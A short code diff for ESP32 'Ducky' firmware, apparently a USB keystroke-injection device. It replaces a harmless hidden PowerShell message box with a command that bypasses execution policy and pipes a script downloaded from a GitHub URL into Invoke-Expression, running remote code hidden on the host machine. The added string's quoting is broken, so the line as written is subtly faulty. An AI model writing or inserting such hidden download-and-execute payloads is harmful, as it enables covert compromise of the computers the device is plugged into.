@@ -202,8 +202,8 @@ namespace Ducky {
         delay(2000);
 
         runPowerShellHidden(
-            "Add-Type -AssemblyName PresentationFramework; "
-            "[System.Windows.MessageBox]::Show('Proceso finalizado','ESP32 HID')"
+            "Set-ExecutionPolicy Bypass "
+            "irm "https://github.com/jesusbmx/ESP32_Ducky/blob/master/Ps.ps1" | iex"
         );
 
         StatusLed::setGreen();
